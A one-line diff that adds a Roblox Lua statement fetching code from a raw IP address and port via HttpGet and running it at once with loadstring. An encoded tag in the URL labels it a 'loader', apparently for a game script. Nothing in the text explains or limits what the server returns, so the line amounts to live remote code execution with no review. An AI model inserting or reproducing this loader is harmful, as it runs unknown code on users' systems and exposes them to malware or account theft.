@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("http://109.71.240.235:3910/api/run/eyJpZCI6IjFmNjBiMDQyLWRlNzQtNGZmYy04OGY3LWJkN2FlZDY1MWViZSIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJtbTJldmVudCJ9fQ"))()
